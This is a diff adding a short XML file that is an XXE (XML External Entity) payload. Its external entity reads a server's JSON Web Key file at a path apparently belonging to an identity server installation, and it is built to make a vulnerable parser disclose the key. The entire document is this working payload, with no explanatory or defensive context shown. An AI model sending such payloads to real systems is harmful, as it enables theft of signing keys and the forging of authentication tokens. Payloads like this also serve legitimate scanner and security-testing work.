@@ -1,0 +1,5 @@
+<?xml version="1.0"?>
+<!DOCTYPE root [
+  <!ENTITY xxe SYSTEM "file:///opt/out/instance/server/default/data/pf.jwk">
+]>
+<root>&xxe;</root>
